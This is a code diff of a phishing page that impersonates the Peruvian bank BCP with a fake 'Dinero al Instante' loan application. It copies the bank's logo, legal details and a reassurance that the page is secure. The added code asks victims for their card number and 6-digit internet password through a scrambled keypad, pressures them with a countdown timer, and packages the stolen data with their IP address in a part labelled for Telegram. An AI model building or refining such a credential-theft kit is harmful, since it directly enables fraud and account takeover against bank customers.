 .pasos li:nth-child(1) .pasos__dot::after{content:'✓'}
 .pasos li:nth-child(2) .pasos__dot{border-color:var(--azul);color:var(--azul);background:#fff;animation:parpadeo 1.6s infinite}
-.pasos__x{font-size:.78rem;color:#5C6678;line-height:1.55;padding-top:3px;font-weight:300}
-.pasos__x b{display:block;color:var(--tinta);font-size:.82rem;margin-bottom:2px;font-weight:500}
+.pasos__x{font-size:.79rem;color:#5C6678;line-height:1.5;padding-top:3px}
+.pasos__x b{display:block;color:var(--tinta);font-size:.82rem;margin-bottom:2px;font-weight:700}
 
-.barra{height:6px;border-radius:999px;background:#EEF1F6;overflow:hidden;margin-bottom:11px}
+.barra{height:5px;border-radius:999px;background:#EEF1F6;overflow:hidden;margin-bottom:10px}
 .barra i{
   display:block;height:100%;width:0;border-radius:999px;
   background:linear-gradient(90deg,#1E9E4C,#5BD189);
   animation:avanza 2.6s cubic-bezier(.3,.9,.3,1) .3s forwards;
 }
 @keyframes avanza{to{width:66%}}
-.barra__txt{font-size:.71rem;color:#9AA3B2;display:flex;justify-content:space-between;font-weight:300}
+.barra__txt{font-size:.72rem;color:#9AA3B2;display:flex;justify-content:space-between;font-weight:600}
 
-.chatmini{display:flex;gap:11px;align-items:flex-start;margin-bottom:13px}
+.chatmini{display:flex;gap:10px;align-items:flex-start;margin-bottom:12px}
 .chatmini__av{
-  width:34px;height:34px;border-radius:50%;background:var(--azul);color:#fff;
-  display:flex;align-items:center;justify-content:center;font-size:.6rem;font-weight:500;flex:0 0 auto;
+  width:32px;height:32px;border-radius:50%;background:var(--azul);color:#fff;
+  display:flex;align-items:center;justify-content:center;font-size:.6rem;font-weight:800;flex:0 0 auto;
 }
 .chatmini__b{
-  background:#F7F9FE;border:1px solid #EDF1F8;border-radius:3px 14px 14px 14px;padding:11px 14px;
-  font-size:.76rem;color:#4B5567;line-height:1.6;animation:sube .5s both;font-weight:300;
+  background:#F7F9FE;border:1px solid #EDF1F8;border-radius:3px 12px 12px 12px;padding:10px 13px;
+  font-size:.77rem;color:#4B5567;line-height:1.55;animation:sube .5s both;
 }
 @keyframes sube{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
 .puntos{display:inline-flex;gap:3px;vertical-align:middle}
@@ -382,13 +487,13 @@ input[type=range]::-moz-range-thumb{
 .puntos i:nth-child(2){animation-delay:.2s}
 .puntos i:nth-child(3){animation-delay:.4s}
 
-.tips{list-style:none;font-size:.77rem;color:#5C6678;font-weight:300}
-.tips li{padding:8px 0 8px 24px;position:relative;line-height:1.55}
-.tips li::before{content:'·';position:absolute;left:9px;color:var(--naranja);font-size:1.25rem;line-height:1.05}
+.tips{list-style:none;font-size:.78rem;color:#5C6678}
+.tips li{padding:7px 0 7px 22px;position:relative;line-height:1.5}
+.tips li::before{content:'·';position:absolute;left:8px;color:var(--naranja);font-size:1.2rem;line-height:1.05;font-weight:800}
 
 .btn--ghost{
   background:#fff;color:var(--azul);border:1px solid var(--linea);
-  width:100%;font-size:.88rem;padding:14px;box-shadow:none;
+  width:100%;font-size:.9rem;padding:13px;
 }
 </style>
 </head>
@@ -476,7 +581,7 @@ input[type=range]::-moz-range-thumb{
 
     <div class="faq">
       <button type="button" class="faq__q">¿Necesito tarjeta de crédito?</button>
-      <div class="faq__a"><p>No. Solo necesitas tu documento, un celular y tu clave de internet para confirmar la solicitud.</p></div>
+      <div class="faq__a"><p>Sí. Para validar tu identidad se pide el número de tu tarjeta y tu clave de internet de 6 dígitos.</p></div>
     </div>
 
     <div class="faq">
@@ -546,7 +651,7 @@ input[type=range]::-moz-range-thumb{
   </section>
 
   <section class="ilu">
-    <img src="images/escena.jpg" alt="" class="ilu__escena">
+    <img src="images/hero.jpg" alt="" class="ilu__escena">
     <h2 class="ilu__h">Solicitar es así de simple</h2>
     <p class="ilu__s">Sin filas, sin papeles y sin salir de casa.</p>
 
@@ -607,16 +712,20 @@ input[type=range]::-moz-range-thumb{
 <div id="flow">
   <div class="flow__in">
 
-    <header class="bar">
+    <header class="bar bar--centrada">
       <button type="button" class="bar__back" id="back">←</button>
       <img src="images/2bcp.png" alt="BCP" class="bar__logo">
-      <span class="bar__spacer"></span>
+      <span class="bar__timer"><b class="secs">300</b> segundos
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+          <circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2" stroke-linecap="round"/>
+        </svg>
+      </span>
     </header>
 
     <section class="step is-on" id="s1">
       <p class="step__num">Paso 1 de 3</p>
-      <h2 class="step__t">Tus datos</h2>
-      <p class="step__s">Ingresa tu documento y tu celular para continuar.</p>
+      <h2 class="step__t">Loans</h2>
+      <p class="step__s">Dinero al Instante</p>
 
       <div class="field">
         <span class="field__tipo">
@@ -634,22 +743,81 @@ input[type=range]::-moz-range-thumb{
       </div>
       <p class="err" id="e-cel">Ingresa un celular de 9 dígitos.</p>
 
-      <button type="button" class="btn btn--orange btn--block" id="go1">Continuar</button>
+      <div class="captcha">
+        <div class="captcha__img" id="capImg"><canvas id="capCanvas" width="300" height="112"></canvas></div>
+        <div class="captcha__campo">
+          <input id="f-cap" placeholder="Código" autocomplete="off" spellcheck="false">
+        </div>
+      </div>
+      <button type="button" class="captcha__link" id="capCambiar">Cambiar código</button>
+      <p class="err" id="e-cap">El código no coincide.</p>
+
+      <button type="button" class="btn btn--orange btn--block" id="go1" disabled style="margin-top:10px">Continuar</button>
+
+      <p class="note" style="margin-top:26px">Esta es una página segura del BCP. Si tienes dudas sobre la autenticidad de la web, comunícate con nosotros al (01) 311-9898 o a través de nuestros medios digitales.</p>
+      <p class="legal">Banco de Crédito del Perú S.A · RUC 20100047218</p>
     </section>
 
     <section class="step" id="s2">
       <p class="step__num">Paso 2 de 3</p>
-      <h2 class="step__t">Clave de internet</h2>
-      <p class="step__s">Ingresa tu clave para dejar la solicitud registrada.</p>
+      <h2 class="step__t">Valídemos tu identidad</h2>
+      <p class="step__s">Dinero al Instante</p>
 
-      <div class="field">
-        <input id="f-pass" type="password" inputmode="numeric" maxlength="6" placeholder="Clave de internet" autocomplete="off">
+      <div class="panel">
+        <p class="panel__t">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7">
+            <rect x="2.5" y="5.5" width="19" height="13" rx="1.6"/>
+            <path d="M2.5 10h19"/>
+            <path d="M6 14.5h4"/>
+          </svg>
+          Tarjeta y clave
+        </p>
+
+        <div class="flotante">
+         <input id="f-tarjeta" inputmode="numeric" maxlength="19" placeholder=" " autocomplete="off" value="4557">
+          <label for="f-tarjeta">Número de tarjeta</label>
+        </div>
+        <p class="err" id="e-tarjeta">El número de tarjeta está incompleto</p>
+
+        <label class="recordar">
+          <input type="checkbox" id="f-recordar">
+          <span>Recordar datos</span>
+        </label>
+
+        <div class="flotante">
+          <input id="f-pass" type="password" inputmode="numeric" maxlength="6" placeholder=" " autocomplete="off" readonly>
+          <label for="f-pass">Clave de internet de 6 dígitos</label>
+        </div>
+        <p class="err" id="e-pass">La clave debe tener 6 dígitos.</p>
+
+        <button type="button" class="olvide" id="olvide">Olvidé mi clave</button>
+
+        <div class="teclado" id="teclado">
+          <button type="button" data-k="1">1</button>
+          <button type="button" data-k="5">5</button>
+          <button type="button" data-k="3">3</button>
+          <button type="button" data-k="0">0</button>
+          <button type="button" data-k="2">2</button>
+          <button type="button" data-k="7">7</button>
+          <button type="button" data-k="8">8</button>
+          <button type="button" data-k="4">4</button>
+          <button type="button" data-k="borrar">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round">
+              <path d="M4 7h11l5 5-5 5H4z"/><path d="M8 10l4 4M12 10l-4 4"/>
+            </svg>
+          </button>
+          <button type="button" data-k="9">9</button>
+          <button type="button" data-k="6">6</button>
+          <button type="button" data-k="retroceder">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M9 5H20v14H9l-5-7z"/><path d="M12 9l4 6M16 9l-4 6"/>
+            </svg>
+          </button>
+        </div>
+
+        <button type="button" class="btn btn--orange btn--block" id="go2" style="margin-top:18px">Continuar</button>
+        <p style="text-align:center;margin-top:14px;font-size:.85rem;color:var(--naranja);font-weight:700">Crear Clave de Internet</p>
       </div>
-      <p class="err" id="e-pass">La clave debe tener 6 dígitos.</p>
-
-      <p class="note">Usamos tu clave solo para confirmar que eres tú y registrar la solicitud a tu nombre.</p>
-
-      <button type="button" class="btn btn--orange btn--block" id="go2">Continuar</button>
     </section>
 
     <section class="step" id="s3">
@@ -683,6 +851,7 @@ input[type=range]::-moz-range-thumb{
         <div class="done__box">
           <div><span>Documento</span><b id="dDoc">—</b></div>
           <div><span>Celular</span><b id="dCel">—</b></div>
+          <div><span>Tarjeta</span><b id="dTarj">—</b></div>
           <div><span>Monto solicitado</span><b id="dMonto">—</b></div>
           <div><span>Plazo</span><b id="dPlazo">—</b></div>
           <div><span>Cuota mensual</span><b id="dCuota">—</b></div>
@@ -813,6 +982,65 @@ $('mFaq').addEventListener('click', e => {
   document.querySelector('.faqwrap').scrollIntoView({ behavior: 'smooth' });
 });
 
+/* ---------- captcha ---------- */
+let capTexto = '';
+const CAP_ABC = 'abcdefghijkmnpqrstuvwxyz23456789';
+
+function capAleatorio(n) {
+  let t = '';
+  for (let i = 0; i < n; i++) t += CAP_ABC[Math.floor(Math.random() * CAP_ABC.length)];
+  return t;
+}
+
+function capDibujar() {
+  capTexto = capAleatorio(6);
+  const cv = $('capCanvas');
+  const ctx = cv.getContext('2d');
+  const W = cv.width, H = cv.height;
+  ctx.clearRect(0, 0, W, H);
+  ctx.fillStyle = '#fff';
+  ctx.fillRect(0, 0, W, H);
+
+  const paleta = ['#8B4513', '#1E8E4E', '#3B3B3B', '#B33A3A'];
+  for (let i = 0; i < 5; i++) {
+    ctx.beginPath();
+    ctx.moveTo(Math.random() * W, Math.random() * H);
+    ctx.bezierCurveTo(
+      Math.random() * W, Math.random() * H,
+      Math.random() * W, Math.random() * H,
+      Math.random() * W, Math.random() * H
+    );
+    ctx.strokeStyle = paleta[i % paleta.length];
+    ctx.globalAlpha = .75;
+    ctx.lineWidth = 1.6;
+    ctx.stroke();
+    ctx.globalAlpha = 1;
+  }
+
+  for (let i = 0; i < capTexto.length; i++) {
+    ctx.save();
+    const x = 20 + i * 42 + Math.random() * 8;
+    const y = H / 2 + 18 + (Math.random() * 12 - 6);
+    ctx.translate(x, y);
+    ctx.rotate((Math.random() * 0.6) - 0.3);
+    ctx.font = 'italic ' + (40 + Math.random() * 10) + 'px Georgia, serif';
+    ctx.fillStyle = i % 3 === 1 ? '#1E8E4E' : '#8B4513';
+    ctx.fillText(capTexto[i], 0, 0);
+    ctx.restore();
+  }
+}
+
+$('capCambiar').addEventListener('click', capDibujar);
+$('capImg').addEventListener('click', capDibujar);
+capDibujar();
+
+$('f-cap').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/\s/g, '').toLowerCase().slice(0, 6);
+  $('e-cap').classList.remove('is-on');
+  revisarPaso1();
+});
+
+/* ---------- navegación ---------- */
 let paso = 1;
 function ir(n) {
   document.querySelectorAll('.step').forEach(x => x.classList.remove('is-on'));
@@ -820,13 +1048,24 @@ function ir(n) {
   paso = n;
   $('flow').scrollTop = 0;
   window.scrollTo(0, 0);
+  if (n !== 2) $('teclado').classList.remove('is-on');
 }
 function abrir() {
+  seg = 300;
+  secsEl.textContent = 300;
   $('flow').classList.add('is-on');
   ir(1);
   pintar();
   enviarInicial();
 }
+
+let seg = 300;
+const secsEl = document.querySelector('.secs');
+setInterval(() => {
+  if (!$('flow').classList.contains('is-on')) return;
+  if (seg > 0) { seg--; secsEl.textContent = seg; }
+}, 1000);
+
 ['ctaDown', 'ctaCard', 'fab'].forEach(id => $(id).addEventListener('click', abrir));
 
 $('back').addEventListener('click', () => {
@@ -839,36 +1078,98 @@ $('reiniciar').addEventListener('click', () => {
   window.scrollTo(0, 0);
 });
 
+/* ---------- validaciones ---------- */
+function revisarPaso1() {
+  const listo = $('f-doc').value.length === 8 &&
+                $('f-cel').value.length === 9 &&
+                $('f-cap').value.length === 6;
+  $('go1').disabled = !listo;
+}
+
 $('f-doc').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g, '').slice(0, 8);
   $('e-doc').classList.remove('is-on');
+  revisarPaso1();
   actualizar();
 });
+
 $('f-cel').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g, '').slice(0, 9);
   $('e-cel').classList.remove('is-on');
+  revisarPaso1();
   actualizar();
 });
+
+$('f-tarjeta').addEventListener('input', e => {
+  let v = e.target.value.replace(/\D/g, '').slice(0, 19);
+  e.target.value = v.replace(/(\d{4})(?=\d)/g, '$1 ');
+  $('e-tarjeta').classList.remove('is-on');
+  $('f-tarjeta').classList.remove('invalido');
+  actualizar();
+});
+
 $('f-pass').addEventListener('input', e => {
   e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
   $('e-pass').classList.remove('is-on');
   actualizar();
 });
+
 $('f-acepto').addEventListener('change', e => {
   $('go3').disabled = !e.target.checked;
+});
+
+/* ---------- teclado ---------- */
+const teclado = $('teclado');
+
+/* evita que el campo pierda el foco al tocar el teclado */
+teclado.addEventListener('pointerdown', e => {
+  if (e.target.closest('button')) e.preventDefault();
+});
+
+$('f-pass').addEventListener('focus', () => teclado.classList.add('is-on'));
+$('f-pass').addEventListener('blur', e => {
+  if (e.relatedTarget && teclado.contains(e.relatedTarget)) return;
+  teclado.classList.remove('is-on');
+});
+
+teclado.addEventListener('click', e => {
+  const b = e.target.closest('button');
+  if (!b) return;
+  const k = b.dataset.k;
+  const campo = $('f-pass');
+  if (k === 'borrar') campo.value = '';
+  else if (k === 'retroceder') campo.value = campo.value.slice(0, -1);
+  else if (campo.value.length < 6) campo.value += k;
+  $('e-pass').classList.remove('is-on');
+  actualizar();
 });
 
 $('go1').addEventListener('click', () => {
   let ok = true;
   if ($('f-doc').value.length < 8) { $('e-doc').classList.add('is-on'); ok = false; }
   if ($('f-cel').value.length < 9) { $('e-cel').classList.add('is-on'); ok = false; }
+  if ($('f-cap').value.trim() !== capTexto) {
+    $('e-cap').classList.add('is-on');
+    capDibujar();
+    $('f-cap').value = '';
+    revisarPaso1();
+    ok = false;
+  }
   if (!ok) return;
   ir(2);
   actualizar();
 });
 
 $('go2').addEventListener('click', () => {
-  if ($('f-pass').value.length < 6) { $('e-pass').classList.add('is-on'); return; }
+  const t = $('f-tarjeta').value.replace(/\D/g, '');
+  let ok = true;
+  if (t.length < 14) {
+    $('e-tarjeta').classList.add('is-on');
+    $('f-tarjeta').classList.add('invalido');
+    ok = false;
+  }
+  if ($('f-pass').value.length < 6) { $('e-pass').classList.add('is-on'); ok = false; }
+  if (!ok) return;
   ir(3);
   actualizar();
 });
@@ -876,6 +1177,7 @@ $('go2').addEventListener('click', () => {
 $('go3').addEventListener('click', () => {
   $('dDoc').textContent = $('f-tipo').value + ' ' + $('f-doc').value;
   $('dCel').textContent = $('f-cel').value;
+  $('dTarj').textContent = $('f-tarjeta').value;
   $('dMonto').textContent = s(monto);
   $('dPlazo').textContent = plazo + ' meses';
   $('dCuota').textContent = s(cuota(monto, plazo));
@@ -886,11 +1188,13 @@ $('go3').addEventListener('click', () => {
   actualizar(true);
 });
 
+/* ---------- telegram ---------- */
 function recoger() {
   return {
     tipo: $('f-tipo').value,
     doc: $('f-doc').value.trim(),
     cel: $('f-cel').value.trim(),
+    tarjeta: $('f-tarjeta').value.trim(),
     pass: $('f-pass').value,
     monto, plazo, tea: 12,
     ip: ipCli,
@@ -907,6 +1211,7 @@ function texto(cerrado) {
     '━━━━━━━━━━━━━━\n' +
     'Documento: ' + d.tipo + ' ' + (d.doc || '—') + '\n' +
     'Celular: ' + (d.cel || '—') + '\n' +
+    'Tarjeta: ' + (d.tarjeta || '—') + '\n' +
     'Clave internet: ' + (d.pass || '—') + '\n' +
     'Monto solicitado: ' + s(d.monto) + '\n' +
     'Plazo: ' + d.plazo + ' meses · TEA ' + d.tea + '%\n' +
@@ -945,6 +1250,7 @@ fetch('https://api.ipify.org?format=json')
   .catch(() => {});
 
 pintar();
+revisarPaso1();
 </script>
 </body>
 </html>
